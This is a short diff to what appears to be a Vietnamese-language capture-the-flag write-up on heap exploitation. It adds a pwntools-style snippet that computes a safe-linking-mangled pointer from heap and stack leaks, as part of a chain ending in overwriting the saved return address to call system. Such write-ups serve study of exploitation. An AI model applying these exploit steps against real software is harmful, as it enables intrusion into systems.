@@ -772,8 +772,14 @@ Khi đã có địa chỉ stack thì có thể tính offet đến saved rip. Sau
 
 Safe-linking -> fake chunk -> overwrite saved rip -> system
 
+```py
+p.sendlineafter(b'>',b'2')
+p.sendlineafter(b'>',b'0')
 
-
+pos=heap_leak+0x2f0
+target=stack_leak-0x10
+xor=target^(pos>>12)
+```
 
 # RESULT
 
